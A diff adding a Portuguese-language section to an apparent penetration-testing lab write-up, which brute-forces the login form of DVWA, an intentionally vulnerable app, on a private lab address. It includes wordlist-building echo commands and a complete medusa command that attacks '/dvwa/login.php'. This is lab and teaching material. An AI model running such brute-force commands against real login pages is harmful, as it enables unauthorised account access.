@@ -59,3 +59,38 @@ Para realmente verificar se as credenciais são validas, iremos inserir na conex
 Acesso concedido a maquina, o ataque foi um sucesso!
 
 
+# Simulando um Ataque de Brute Force de Senhas em Formulario Web
+
+### 1. Reconhecimento
+
+Primeiramente verificaremos como o comportamento do alvo, ao acessar o formulario foi verificado que, quando são inseridas credenciais não validas, a pagina manda um retorno de "Login failed", essa informação será bastante util para a penetração.
+
+![alt text](images/DVWA.png)
+
+### 2. Preparação
+
+Para a quebra de senhas, utilizaremos duas wordlists criadas no proprio terminal da maquina atacante, com as credenciais mais utilizadas na internet.
+
+Lista de Usuarios: usuario.txt
+Lista de Senhas: senha.txt
+
+![alt text](images/Wordlists.png)
+
+'''bash
+echo -e "usuario\nadm\nmsf\nadmin\nhost\nnmsfadmin\nuser" > usuario.txt
+echo -e "nmsfadimin\npass\npassword\nsenha123\npassword321\npass123\n123" > senha.txt
+'''
+
+### 3. Ataque
+
+
+
+![alt text](images/Teste_credenciais_formulario-web.png)
+
+'''bash
+medusa -h 10.0.2.3 -U usuario.txt -P senha.txt -M http \
+-m PAGE:'/dvwa/login.php' \
+-m FORM:'username=^USER^&password=^PASS^&Login=Login' \
+-m 'FAIL=Login failed' -t 6
+'''
+
